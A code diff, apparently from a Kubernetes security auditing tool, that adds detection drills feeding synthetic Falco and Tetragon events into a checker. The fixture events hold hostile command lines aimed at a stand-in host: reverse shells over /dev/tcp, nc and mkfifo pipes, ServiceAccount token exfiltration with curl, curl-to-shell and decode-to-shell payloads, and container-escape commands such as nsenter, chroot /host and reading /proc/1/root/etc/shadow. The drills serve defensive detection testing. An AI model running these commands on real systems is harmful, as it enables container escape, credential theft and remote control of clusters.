@@ -475,6 +475,273 @@ def _stage_shadow(inputs: Inputs, t: Target, ts: str) -> str:
     return why
 
 
+STDIO_RULE = "kube-noob drill: stream copy"
+METADATA_RULE = "kube-noob drill: link local"
+
+
+def _stage_fields(inputs: Inputs, t: Target, ts: str, rule: str, fields: dict[str, Any]) -> str:
+    """A Falco rule of the operator's own at Notice, whose output fields are the stock rule's (G570)."""
+    why = _needs_falco(inputs)
+    if not why and inputs.sensor is not None:
+        event = _falco(t, ts, priority="Notice")
+        event["rule"] = rule
+        event["output"] = f"Notice {rule}"
+        event["output_fields"] |= fields
+        inputs.sensor.append(json.dumps(event))
+    return why
+
+
+def _stage_stdio(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_fields(
+        inputs,
+        t,
+        ts,
+        STDIO_RULE,
+        {"evt.type": "dup", "fd.type": "ipv4", "evt.rawres": 1, "proc.tty": 0},
+    )
+
+
+def _stage_metadata(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_fields(inputs, t, ts, METADATA_RULE, {"evt.type": "connect", "fd.sip": "169.254.169.254"})
+
+
+def _stage_dev_tcp(inputs: Inputs, t: Target, ts: str) -> str:
+    """A shell in the pod's own container whose arguments redirect through ``/dev/tcp`` (G570)."""
+    why = _needs_tetragon(inputs)
+    containers = _get(t.pod, "spec", "containers") or []
+    name = str(containers[0].get("name") or "") if containers and isinstance(containers[0], dict) else ""
+    if not why and not name:
+        why = "the pod spec names no container to run the shell in"
+    if not why and inputs.sensor is not None:
+        body = _shadow_exec(t, ts)
+        process = body["process_exec"]["process"]
+        process["binary"] = "/bin/bash"
+        process["arguments"] = "-c 'bash -i >& /dev/tcp/203.0.113.5/4444 0>&1'"
+        process["pod"]["container"]["name"] = name
+        inputs.sensor.append(json.dumps(body))
+    return why
+
+
+NC_RULE = "kube-noob drill: netcat"
+INIT_NAME = "kube-noob-drill-init"
+
+
+def _stage_nc(inputs: Inputs, t: Target, ts: str) -> str:
+    """``nc -e /bin/sh`` under a Falco rule of the operator's own, at Notice (G571)."""
+    return _stage_fields(
+        inputs,
+        t,
+        ts,
+        NC_RULE,
+        {
+            "evt.type": "execve",
+            "proc.name": "nc",
+            "proc.exepath": "/usr/bin/nc",
+            "proc.tty": 0,
+            "proc.cmdline": "nc -e /bin/sh 203.0.113.5 4444",
+        },
+    )
+
+
+def _stage_shape(inputs: Inputs, t: Target, ts: str, rule: str, name: str, exe: str, cmdline: str) -> str:
+    """One exec under a Falco rule of the operator's own, at Notice, read by its command line (G573-G578)."""
+    return _stage_fields(
+        inputs,
+        t,
+        ts,
+        rule,
+        {"evt.type": "execve", "proc.name": name, "proc.exepath": exe, "proc.tty": 0, "proc.cmdline": cmdline},
+    )
+
+
+def _stage_busybox(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: busybox", "busybox", "/bin/busybox", "busybox nc -e /bin/sh 203.0.113.5 4444"
+    )
+
+
+def _stage_python(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs,
+        t,
+        ts,
+        "kube-noob drill: python",
+        "python3",
+        "/usr/bin/python3",
+        "python3 -c 'import os; os.system(\"/bin/sh\")'",
+    )
+
+
+def _stage_nsenter(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: nsenter", "nsenter", "/usr/bin/nsenter", "nsenter -t 1 -m -u -i -n /bin/bash"
+    )
+
+
+def _stage_ssh(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: ssh", "ssh", "/usr/bin/ssh", "ssh -R 4444:127.0.0.1:22 user@203.0.113.5"
+    )
+
+
+def _stage_pipe(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs,
+        t,
+        ts,
+        "kube-noob drill: pipe",
+        "sh",
+        "/bin/sh",
+        "sh -c 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 203.0.113.5 4444'",
+    )
+
+
+def _stage_kubectl(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: kubectl", "kubectl", "/usr/bin/kubectl", "kubectl exec -n shop web -- sh"
+    )
+
+
+def _stage_token_line(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs,
+        t,
+        ts,
+        "kube-noob drill: token",
+        "curl",
+        "/usr/bin/curl",
+        "curl --data-binary @/var/run/secrets/kubernetes.io/serviceaccount/token https://203.0.113.5/",
+    )
+
+
+def _stage_decode(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs,
+        t,
+        ts,
+        "kube-noob drill: decode",
+        "sh",
+        "/bin/sh",
+        "sh -c 'echo aGVsbG8= | base64 -d | sh'",
+    )
+
+
+def _stage_fetch(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: fetch", "sh", "/bin/sh", "sh -c 'curl -fsSL https://203.0.113.5/a.sh | sh'"
+    )
+
+
+def _stage_xxd(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(inputs, t, ts, "kube-noob drill: xxd", "sh", "/bin/sh", "sh -c 'xxd -r -p /tmp/p | sh'")
+
+
+def _stage_mount(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(inputs, t, ts, "kube-noob drill: mount", "mount", "/bin/mount", "mount -t proc proc /host/proc")
+
+
+def _stage_modprobe(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(inputs, t, ts, "kube-noob drill: modprobe", "modprobe", "/sbin/modprobe", "modprobe overlay")
+
+
+def _stage_dd(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(inputs, t, ts, "kube-noob drill: dd", "dd", "/bin/dd", "dd if=/dev/sda of=/tmp/disk bs=1M")
+
+
+def _stage_preload(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: preload", "sh", "/bin/sh", "sh -c 'echo x >> /etc/ld.so.preload'"
+    )
+
+
+def _stage_unshare(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(inputs, t, ts, "kube-noob drill: unshare", "unshare", "/usr/bin/unshare", "unshare -m /bin/sh")
+
+
+def _stage_chroot(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(inputs, t, ts, "kube-noob drill: chroot", "chroot", "/usr/sbin/chroot", "chroot /host /bin/sh")
+
+
+def _stage_flush(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(inputs, t, ts, "kube-noob drill: flush", "iptables", "/usr/sbin/iptables", "iptables -F")
+
+
+def _stage_setuid(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(inputs, t, ts, "kube-noob drill: setuid", "chmod", "/bin/chmod", "chmod 4755 /bin/sh")
+
+
+def _stage_pivot(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: pivot", "pivot_root", "/usr/sbin/pivot_root", "pivot_root /new /old"
+    )
+
+
+def _stage_priv(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: priv", "setpriv", "/usr/bin/setpriv", "setpriv --reuid=0 /bin/sh"
+    )
+
+
+def _stage_sysctl(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs,
+        t,
+        ts,
+        "kube-noob drill: sysctl",
+        "sysctl",
+        "/usr/sbin/sysctl",
+        "sysctl -w kernel.modprobe=/tmp/pwn",
+    )
+
+
+def _stage_proc1(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(inputs, t, ts, "kube-noob drill: proc1", "cat", "/bin/cat", "cat /proc/1/root/etc/shadow")
+
+
+def _stage_kexec(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(inputs, t, ts, "kube-noob drill: kexec", "kexec", "/usr/sbin/kexec", "kexec -l /boot/vmlinuz")
+
+
+def _stage_bpf(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs,
+        t,
+        ts,
+        "kube-noob drill: bpf",
+        "bpftool",
+        "/usr/sbin/bpftool",
+        "bpftool prog load /tmp/x.o /sys/fs/bpf/x",
+    )
+
+
+def _stage_init_late(inputs: Inputs, t: Target, ts: str) -> str:
+    """An exec in an init container the kubelet says had terminated a minute earlier (G572)."""
+    why = _needs_tetragon(inputs)
+    if why or inputs.sensor is None:
+        return why
+    spec = t.pod.setdefault("spec", {})
+    if not isinstance(spec, dict):
+        return "the pod spec is not an object"
+    inits = spec.setdefault("initContainers", [])
+    if isinstance(inits, list) and not any(isinstance(c, dict) and c.get("name") == INIT_NAME for c in inits):
+        inits.append({"name": INIT_NAME, "image": "example.invalid/drill:1"})
+    status = t.pod.setdefault("status", {})
+    if not isinstance(status, dict):
+        return "the pod status is not an object"
+    statuses = status.setdefault("initContainerStatuses", [])
+    when = runtime.parse_time(ts)
+    finished = (when - timedelta(seconds=60)).astimezone(UTC).strftime("%Y-%m-%dT%H:%M:%SZ")
+    if isinstance(statuses, list):
+        statuses.append({"name": INIT_NAME, "state": {"terminated": {"exitCode": 0, "finishedAt": finished}}})
+    body = _shadow_exec(t, ts)
+    process = body["process_exec"]["process"]
+    process["binary"] = "/bin/true"
+    process["arguments"] = ""
+    process["pod"]["container"]["name"] = INIT_NAME
+    inputs.sensor.append(json.dumps(body))
+    return ""
+
+
 def _workload(report: dict[str, Any], ref: str) -> dict[str, Any]:
     return next((w for w in report.get("workloads", []) if w.get("workload") == ref), {})
 
@@ -672,6 +939,270 @@ DRILLS: tuple[Drill, ...] = (
         "give Tetragon's process_exec events for the pod's node, with the pod and container names",
         _stage_shadow,
         _because(SHADOW),
+    ),
+    Drill(
+        "stdio-to-network",
+        "stdout duplicated onto a network socket in the pod, under a Falco rule name of the operator's own, at Notice",
+        "G570",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, evt.rawres, fd.type and container.id",
+        _stage_stdio,
+        _because("network socket"),
+    ),
+    Drill(
+        "metadata-connect",
+        "a connection from the pod to the cloud metadata address, under a Falco rule name of the operator's own",
+        "G570",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, fd.sip and container.id",
+        _stage_metadata,
+        _because(METADATA_RULE),
+    ),
+    Drill(
+        "dev-tcp",
+        "a shell in the pod's own container whose command line redirects through /dev/tcp",
+        "G570",
+        "sensor-events",
+        "give Tetragon's process_exec events for the pod, with the process arguments",
+        _stage_dev_tcp,
+        _because("/dev/tcp"),
+    ),
+    Drill(
+        "nc-handed-shell",
+        "nc run in the pod with -e /bin/sh, under a Falco rule name of the operator's own, at Notice",
+        "G571",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
+        _stage_nc,
+        _because("hands a shell"),
+    ),
+    Drill(
+        "init-after-exit",
+        "a process in an init container whose status says it had already terminated",
+        "G572",
+        "sensor-events",
+        "give Tetragon's process_exec events, and the Pods with status.initContainerStatuses",
+        _stage_init_late,
+        _because("finishedAt"),
+    ),
+    Drill(
+        "busybox-handed-shell",
+        "busybox nc -e /bin/sh in the pod, under a Falco rule name of the operator's own, at Notice",
+        "G573",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
+        _stage_busybox,
+        _because("hands a shell"),
+    ),
+    Drill(
+        "interpreter-shell",
+        "python -c that calls a shell, under a Falco rule name of the operator's own, at Notice",
+        "G574",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
+        _stage_python,
+        _because("runs a shell"),
+    ),
+    Drill(
+        "nsenter",
+        "nsenter into another namespace from the pod, under a Falco rule name of the operator's own",
+        "G575",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
+        _stage_nsenter,
+        _because("another namespace"),
+    ),
+    Drill(
+        "ssh-reverse",
+        "ssh -R from the pod, under a Falco rule name of the operator's own, at Notice",
+        "G576",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
+        _stage_ssh,
+        _because("reverse tunnel"),
+    ),
+    Drill(
+        "pipe-shell",
+        "a shell in the pod whose command line pipes a shell to nc through mkfifo",
+        "G577",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
+        _stage_pipe,
+        _because("pipes a shell"),
+    ),
+    Drill(
+        "kube-client",
+        "kubectl exec run inside the pod, under a Falco rule name of the operator's own, at Notice",
+        "G578",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
+        _stage_kubectl,
+        _because("talks to the API"),
+    ),
+    Drill(
+        "token-on-cmdline",
+        "curl in the pod posting the ServiceAccount token file, under a Falco rule name of the operator's own",
+        "G579",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id, or Tetragon process_exec "
+        "with the process arguments",
+        _stage_token_line,
+        _because("ServiceAccount token"),
+    ),
+    Drill(
+        "decode-shell",
+        "a shell in the pod that decodes base64 and pipes it to a shell",
+        "G580",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id, or Tetragon process_exec "
+        "with the process arguments",
+        _stage_decode,
+        _because("decodes a payload"),
+    ),
+    Drill(
+        "fetch-shell",
+        "curl piped into a shell in the pod, under a Falco rule name of the operator's own",
+        "G581",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id, or Tetragon process_exec "
+        "with the process arguments",
+        _stage_fetch,
+        _because("fetches a script"),
+    ),
+    Drill(
+        "xxd-decode",
+        "xxd -r piped into a shell in the pod",
+        "G582",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_xxd,
+        _because("decodes a payload"),
+    ),
+    Drill(
+        "mount-host",
+        "mount -t proc from the pod, under a Falco rule name of the operator's own",
+        "G583",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_mount,
+        _because("host filesystem"),
+    ),
+    Drill(
+        "kernel-module",
+        "modprobe from the pod, under a Falco rule name of the operator's own",
+        "G584",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_modprobe,
+        _because("kernel module"),
+    ),
+    Drill(
+        "host-disk",
+        "dd of a host disk from the pod, under a Falco rule name of the operator's own",
+        "G585",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_dd,
+        _because("host disk"),
+    ),
+    Drill(
+        "host-write",
+        "a shell in the pod appending to /etc/ld.so.preload",
+        "G586",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_preload,
+        _because("host startup"),
+    ),
+    Drill(
+        "unshare",
+        "unshare -m from the pod, under a Falco rule name of the operator's own",
+        "G588",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_unshare,
+        _because("new namespace"),
+    ),
+    Drill(
+        "chroot",
+        "chroot /host from the pod, under a Falco rule name of the operator's own",
+        "G588",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_chroot,
+        _because("changes the root"),
+    ),
+    Drill(
+        "filter-flush",
+        "iptables -F from the pod, under a Falco rule name of the operator's own",
+        "G589",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_flush,
+        _because("packet filter"),
+    ),
+    Drill(
+        "setuid-chmod",
+        "chmod 4755 of a shell from the pod, under a Falco rule name of the operator's own",
+        "G590",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_setuid,
+        _because("setuid"),
+    ),
+    Drill(
+        "pivot-root",
+        "pivot_root /new from the pod, under a Falco rule name of the operator's own",
+        "G593",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_pivot,
+        _because("pivot_root"),
+    ),
+    Drill(
+        "priv-keep",
+        "setpriv --reuid=0 from the pod, under a Falco rule name of the operator's own",
+        "G594",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_priv,
+        _because("keeps privilege"),
+    ),
+    Drill(
+        "sysctl-write",
+        "sysctl -w kernel.modprobe from the pod, under a Falco rule name of the operator's own",
+        "G595",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_sysctl,
+        _because("kernel control"),
+    ),
+    Drill(
+        "proc1-root",
+        "cat of a path under /proc/1/root from the pod, under a Falco rule name of the operator's own",
+        "G596",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_proc1,
+        _because("/proc/1/root"),
+    ),
+    Drill(
+        "kexec",
+        "kexec -l from the pod, under a Falco rule name of the operator's own",
+        "G597",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_kexec,
+        _because("kexec"),
+    ),
+    Drill(
+        "bpf-load",
+        "bpftool prog load from the pod, under a Falco rule name of the operator's own",
+        "G598",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_bpf,
+        _because("bpftool"),
     ),
 )
 
